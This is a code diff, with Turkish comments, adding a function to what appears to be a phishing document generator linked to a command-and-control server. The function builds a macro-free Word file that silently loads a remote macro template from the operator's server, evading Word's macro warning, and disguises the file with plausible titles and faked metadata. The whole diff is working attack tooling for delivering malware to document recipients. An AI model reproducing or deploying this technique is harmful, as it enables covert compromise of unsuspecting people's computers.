@@ -173,6 +173,87 @@ def _content_part_for(kind):
     }[kind]
 
 
+def make_docx_template_injection(c2_url, out_dir="payloads", filename=None):
+    """SABLO ENJEKSIYONU: makro icermeyen temiz .docx uretir (Word acilista
+    makro uyari banneri GOSTERMEZ), belgenin attachedTemplate ozelligi
+    bizim sunucudaki pt.dotm'ye isaret eder. Word sablonu indirir ve
+    makro orada sessizce calisir.
+
+    Word'un kendi urettigi templates/template.docx kopyalanir; sadece
+    settings.xml'e attachedTemplate koprusu + ilgili iliski eklenir.
+    """
+    base = os.path.dirname(os.path.abspath(__file__))
+    template = os.path.join(base, "templates", "template.docx")
+    if not os.path.exists(template):
+        raise FileNotFoundError(f"Sablon bulunamadi: {template} "
+                                f"(build_templates.ps1 calistirilmali)")
+    if not c2_url.startswith(("http://", "https://")):
+        c2_url = "https://" + c2_url
+    os.makedirs(out_dir, exist_ok=True)
+    if not filename:
+        filename = _pick(WORD_TITLES).replace(" ", "_") + \
+            f"_{datetime.now().strftime('%Y%m%d')}.docx"
+    if not filename.lower().endswith(".docx"):
+        filename += ".docx"
+    out_path = os.path.join(out_dir, filename)
+
+    rel = (f'<Relationship Id="rIdAtt" Type="http://'
+           f'schemas.openxmlformats.org/officeDocument/2006/'
+           f'relationships/attachedTemplate" Target="{c2_url}'
+           f'/file/pt.dotm" TargetMode="External"/>')
+    tag = ('<w:attachedTemplate xmlns:r="http://'
+           'schemas.openxmlformats.org/officeDocument/2006/'
+           'relationships" r:id="rIdAtt"/>')
+
+    src = zipfile.ZipFile(template, "r")
+    out = zipfile.ZipFile(out_path, "w", zipfile.ZIP_DEFLATED)
+    had_settings_rels = "word/_rels/settings.xml.rels" in src.namelist()
+    try:
+        for item in src.infolist():
+            name = item.filename
+            data = src.read(name)
+            if name == "word/settings.xml":
+                txt = data.decode("utf-8", errors="replace")
+                if "attachedTemplate" not in txt:
+                    m = re.search(r"<w:defaultTabStop[^>]*/>", txt)
+                    if m:
+                        txt = txt[:m.start()] + tag + txt[m.start():]
+                    else:
+                        m2 = re.search(r"<w:settings[^>]*>", txt)
+                        if m2:
+                            txt = txt[:m2.end()] + tag + txt[m2.end():]
+                data = txt.encode("utf-8")
+            elif name == "word/_rels/settings.xml.rels":
+                txt = data.decode("utf-8", errors="replace")
+                if "attachedTemplate" not in txt:
+                    txt = txt.replace("</Relationships>",
+                                      rel + "</Relationships>")
+                data = txt.encode("utf-8")
+            elif name == "docProps/core.xml":
+                ident, _ = _make_content("word")
+                data = _touch_core(data, ident, "Belge")
+            elif name == "[Content_Types].xml":
+                data = _ensure_content_types(data)
+            elif name == "_rels/.rels":
+                data = _ensure_root_rels(data)
+            out.writestr(item, data)
+        if not had_settings_rels:
+            out.writestr(
+                "word/_rels/settings.xml.rels",
+                ('<?xml version="1.0" encoding="UTF-8" standalone="yes"?>\n'
+                 '<Relationships xmlns="http://schemas.openxmlformats.org/'
+                 'package/2006/relationships">' + rel +
+                 '</Relationships>').encode("utf-8"))
+        ident, _ = _make_content("word")
+        out.writestr("docProps/custom.xml",
+                     _build_custom_xml(c2_url,
+                                       ident["company"]).encode("utf-8"))
+    finally:
+        src.close()
+        out.close()
+    return out_path
+
+
 def generate(template_path, out_path, c2_url):
     """Sablonu acar, icerik + CryptonC2 ozelligini enjekte eder, yazar."""
     ident, replacements = _make_content(_kind_of(template_path))
